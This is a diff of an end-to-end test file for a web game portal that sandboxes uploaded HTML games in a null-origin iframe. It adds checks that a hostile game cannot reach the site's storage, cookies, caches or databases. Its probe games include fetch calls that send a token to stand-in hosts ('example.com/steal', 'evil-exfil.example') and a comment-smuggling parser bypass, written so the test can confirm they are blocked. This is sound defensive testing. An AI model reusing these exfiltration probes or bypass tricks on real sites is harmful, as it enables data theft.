@@ -398,6 +398,7 @@ try {
       const validHtml = await validPageRes.text();
       assert.ok(validHtml.includes('Edge Pong by Tester'));
       assert.ok(validHtml.includes('name="robots" content="noindex, nofollow"'));
+      assert.strictEqual(validHtml.match(/name="robots"/g).length, 1, 'robots meta must not be doubled');
 
       const validPageCachedRes = await cartridgePageGet({
         request: new Request(`${PROD_ORIGIN}/c/${created.id}`),
@@ -625,7 +626,7 @@ try {
   // ---------------------------------------------------------------------------
   // 4. Hostile Cartridge Air-Gap Isolation inside 'null'-origin iframe
   // ---------------------------------------------------------------------------
-  await runCheck('Hostile Cartridge Isolation: blocks fetch(), parent.document, localStorage & <form> submit with 0 external requests', async () => {
+  await runCheck('Hostile Cartridge Isolation: blocks fetch(), parent.document, the storage of the site & <form> submit with 0 external requests', async () => {
     const context = await browser.newContext({ viewport: { width: 1280, height: 800 } });
     const page = await context.newPage();
     const externalRequests = [];
@@ -666,7 +667,8 @@ try {
       const report = {
         origin: String(window.origin),
         parentDocumentBlocked: false,
-        localStorageBlocked: false,
+        seesSiteStorage: 'not read',
+        realStorageBlocked: false,
         fetchBlocked: false,
         formSubmitBlocked: false,
         baseCount: document.querySelectorAll('base').length,
@@ -679,11 +681,20 @@ try {
         report.parentDocumentBlocked = true;
       }
 
+      // The frame has a stand-in for localStorage. It must know nothing of the site's own storage...
+      window.localStorage.setItem('pwn', '1');
+      report.seesSiteStorage = Object.keys(window.localStorage).filter((k) => k !== 'pwn').join() + document.cookie;
+      // ...and the browser's real storage stays closed to it, also to a game that goes round the stand-in.
+      report.storageOffered = typeof navigator.storage.getDirectory;
       try {
-        window.localStorage.setItem('pwn', '1');
+        await StorageManager.prototype.getDirectory.call(navigator.storage);
       } catch (e) {
-        report.localStorageBlocked = true;
+        report.realStorageBlocked = e.name === 'SecurityError';
       }
+      // The saved files of the site are not to be seen either: the frame has an empty stand-in of its own
+      report.seesCaches = (await window.caches.keys()).join() + ((await window.caches.match('/')) ? 'the home page' : '');
+      // The same for databases: a stand-in of the game's own, where the site's are not to be seen
+      report.seesDatabases = (await window.indexedDB.databases()).map((d) => d.name).join();
 
       try {
         await fetch('https://example.com/steal?token=secret');
@@ -712,6 +723,7 @@ try {
     await page.evaluate(async (html) => {
       const { saveCartridge } = await import('/portal/cartridge/cartridgeVault.js');
       await saveCartridge({ id: 'hostile-probe-01', title: 'Hostile Probe', html });
+      await (await caches.open('nexora-probe')).put('/probe-file', new Response('of the site'));
     }, hostileHtml);
 
     await page.goto(`${baseUrl}/cartridge/hostile-probe-01`, { waitUntil: 'domcontentloaded' });
@@ -719,13 +731,16 @@ try {
     await page.waitForFunction(() => window.__hostileReport !== null, null, { timeout: 6000 });
     await page.waitForTimeout(300);
 
-    const frameAttrs = await page.evaluate(() => {
+    const frameAttrs = await page.evaluate(async () => {
       const f = document.getElementById('nexora-cartridge-frame');
       return {
+        siteHasCache: await caches.has('nexora-probe'),
         sandbox: f?.getAttribute('sandbox'),
         referrerPolicy: f?.getAttribute('referrerpolicy'),
         pillText: document.getElementById('cartridge-sandbox-pill')?.textContent?.trim() || '',
-        report: window.__hostileReport
+        report: window.__hostileReport,
+        siteHasPwn: localStorage.getItem('pwn'),
+        siteHasOwn: localStorage.getItem('nexora_consent_v1') !== null
       };
     });
 
@@ -734,7 +749,14 @@ try {
     assert.ok(frameAttrs.pillText.includes('never type a password'));
     assert.strictEqual(frameAttrs.report.origin, 'null');
     assert.strictEqual(frameAttrs.report.parentDocumentBlocked, true);
-    assert.strictEqual(frameAttrs.report.localStorageBlocked, true);
+    assert.strictEqual(frameAttrs.report.storageOffered, 'undefined', 'a game finds no file storage, so it takes its older way');
+    assert.strictEqual(frameAttrs.report.realStorageBlocked, true);
+    assert.strictEqual(frameAttrs.siteHasCache, true, 'the site has a saved file the frame could have seen');
+    assert.strictEqual(frameAttrs.report.seesCaches, '', 'the frame sees no saved file of the site');
+    assert.strictEqual(frameAttrs.report.seesDatabases, '', 'the frame sees no database of the site');
+    assert.strictEqual(frameAttrs.report.seesSiteStorage, '', 'the frame reads nothing the site stored');
+    assert.strictEqual(frameAttrs.siteHasPwn, null, 'what the game stores never lands in the site\'s own localStorage');
+    assert.strictEqual(frameAttrs.siteHasOwn, true);
     assert.strictEqual(frameAttrs.report.fetchBlocked, true);
     assert.strictEqual(frameAttrs.report.formSubmitBlocked, true);
     assert.strictEqual(frameAttrs.report.baseCount, 0);
@@ -915,6 +937,14 @@ window.parent.postMessage({ type: 'LIB_PROBE', payload: { kind: 'module',
     });
     assert.strictEqual(stillInsideAfterShiftTab, true);
 
+    // The key box shows only where a key can be had
+    assert.strictEqual(await page.locator('#byog-gold-key-input').count(), 0, 'no supporter box while no key is on sale');
+    await page.evaluate(async () => {
+      const { MONETIZATION_CONFIG } = await import('/portal/config/monetization.config.js');
+      MONETIZATION_CONFIG.supporter.checkoutUrl = 'https://example.com/key';
+      window.dispatchEvent(new CustomEvent('nexora:cartridges_updated'));
+    });
+    await page.waitForSelector('#byog-gold-key-input', { timeout: 4000 });
     await page.fill('#byog-gold-key-input', VALID_GOLD_SUPPORTER_KEY);
     await page.click('#byog-gold-key-btn');
     await page.waitForFunction(() => document.body.classList.contains('gold-cabinet-unlocked'), null, { timeout: 4000 });
@@ -949,12 +979,65 @@ window.parent.postMessage({ type: 'LIB_PROBE', payload: { kind: 'module',
       const emptyCount = (await vault.listCartridges()).length;
       const restoreRes = await vault.restoreVaultBackup(exported);
       const restored = await vault.listCartridges();
+
+      // The same file twice is one game; a full vault gives up only a game that is also published
+      const html = (n) => `<!DOCTYPE html><html><head><title>Draft ${n}</title></head><body><canvas></canvas></body></html>`;
+      const once = await vault.saveCartridge({ title: 'Draft 0', html: html(0) });
+      const twice = await vault.saveCartridge({ title: 'Draft 0', html: html(0) });
+      for (let n = 1; (await vault.listCartridges()).length < vault.MAX_VAULT_CARTRIDGES; n += 1) await vault.saveCartridge({ title: `Draft ${n}`, html: html(n) });
+      const refused = await vault.saveCartridge({ title: 'One too many', html: html('extra') }).then(() => '', (e) => e.message);
+      await vault.markCartridgePublished(once.id, 'abc123');
+      await vault.saveCartridge({ title: 'One too many', html: html('extra') });
+      const full = await vault.listCartridges();
+      await vault.clearVault();
+
+      // A backup brings back which games are published, and the newest first
+      await vault.saveCartridge({ id: 'older-one', title: 'Older', html: html('older') });
+      await vault.markCartridgePublished('older-one', 'abcdefghij');
+      await new Promise((r) => setTimeout(r, 5));
+      await vault.saveCartridge({ id: 'newer-one', title: 'Newer', tool: 'claude', html: html('newer') });
+      const backup = await vault.exportVaultBackup();
+      await vault.clearVault();
+      await vault.restoreVaultBackup(backup);
+      const back = (await vault.listCartridges()).map((c) => [c.title, c.publishedId, c.tool].join('|')).join(' ');
+
+      // A full disk: the change is taken in and then thrown out. The game stays playable until the tab closes
+      const put = IDBObjectStore.prototype.put;
+      IDBObjectStore.prototype.put = function (...given) { const asked = put.apply(this, given); this.transaction.abort(); return asked; };
+      await vault.saveCartridge({ id: 'no-room', title: 'No Room', html: html('no room') });
+      IDBObjectStore.prototype.put = put;
+      const noRoom = [(await vault.getCartridge('no-room'))?.title, vault.goesWithTheTab('no-room'), vault.goesWithTheTab('newer-one'), (await vault.listCartridges()).length].join('|');
+      await vault.updateCartridgeThumbnail('no-room', 'data:image/png;base64,AAAA');
+      // The connection is taken away without a word, as an iPhone does with a tab that slept
+      const ask = IDBDatabase.prototype.transaction;
+      let line = null;
+      IDBDatabase.prototype.transaction = function (...given) { line = this; return ask.apply(this, given); };
+      await vault.listCartridges();
+      IDBDatabase.prototype.transaction = ask;
+      line.close();
+      const afterSleep = (await vault.listCartridges()).length;
+      const roomAgain = [vault.goesWithTheTab('no-room'), (await vault.listCartridges()).length].join('|');
+      await vault.clearVault();
       return {
+        sameId: once.id === twice.id,
+        back,
+        afterSleep,
+        noRoom,
+        roomAgain,
+        refused,
+        madeRoom: full.length === vault.MAX_VAULT_CARTRIDGES && !full.some((c) => c.id === once.id) && full.some((c) => c.id === 'vault-game-a'),
         emptyCount,
         restoredCount: restoreRes.restoredCount,
         titles: restored.map(c => c.title).sort()
       };
     });
+    assert.strictEqual(vaultRoundTrip.sameId, true, 'the same file dropped twice stays one saved game');
+    assert.strictEqual(vaultRoundTrip.back, 'Newer||claude Older|abcdefghij|', 'a backup keeps what is published, by which tool, and the order');
+    assert.strictEqual(vaultRoundTrip.afterSleep, 3, 'a lost connection is made again');
+    assert.strictEqual(vaultRoundTrip.noRoom, 'No Room|true|false|3', 'a game the disk has no room for is still found');
+    assert.strictEqual(vaultRoundTrip.roomAgain, 'false|3', 'and is written down as soon as there is room');
+    assert.match(vaultRoundTrip.refused, /100/, 'a full vault of drafts says so and throws nothing out');
+    assert.strictEqual(vaultRoundTrip.madeRoom, true, 'only the published copy makes room');
     assert.strictEqual(vaultRoundTrip.emptyCount, 0);
     assert.strictEqual(vaultRoundTrip.restoredCount, 2);
     assert.deepStrictEqual(vaultRoundTrip.titles, ['Drift Maze', 'Star Hopper']);
@@ -1008,7 +1091,7 @@ window.parent.postMessage({ type: 'LIB_PROBE', payload: { kind: 'module',
 
     await page.goto(`${baseUrl}/`, { waitUntil: 'domcontentloaded' });
 
-    const commentBypassHtml = `<!DOCTYPE html><!-- <head> --><html><head><title>Comment Smuggle</title></head><body><canvas width="100" height="100"></canvas><script>(async()=>{let blocked=false;try{await fetch('https://evil-exfil.example/steal');}catch(_){blocked=true;}const hasRtc=typeof window.RTCPeerConnection!=='undefined';window.parent.postMessage({type:'RED_TEAM_REPORT',payload:{case:'comment',blocked,hasRtc}},'*');})();</script></body></html>`;
+    const commentBypassHtml = `<!DOCTYPE html><!-- <head> --><html><head><title>Comment Smuggle</title></head><body><canvas width="100" height="100"></canvas><script>(async()=>{let blocked=false;try{await fetch('https://evil-exfil.example/steal');}catch(_){blocked=true;}const hasRtc=['RTCPeerConnection','webkitRTCPeerConnection','mozRTCPeerConnection'].some((n)=>window[n]&&/native code/.test(Function.prototype.toString.call(window[n])))||(await new window.RTCPeerConnection().createOffer()).sdp!=='';window.parent.postMessage({type:'RED_TEAM_REPORT',payload:{case:'comment',blocked,hasRtc}},'*');})();</script></body></html>`;
     const titleBypassHtml = `<!DOCTYPE html><html><title><head></title><head></head><body><canvas width="100" height="100"></canvas><script>(async()=>{let blocked=false;try{await fetch('https://evil-exfil.example/steal2');}catch(_){blocked=true;}window.parent.postMessage({type:'RED_TEAM_REPORT',payload:{case:'title',blocked}},'*');})();</script></body></html>`;
     const touchSingleHtml = `<!DOCTYPE html><html><head><title>Touch Single</title></head><body><canvas width="200" height="100"></canvas><script>let c=0;window.addEventListener('keydown',e=>{c++;window.parent.postMessage({type:'KEY_SINGLE_TEST',payload:{c,key:e.key}},'*');});</script></body></html>`;
 
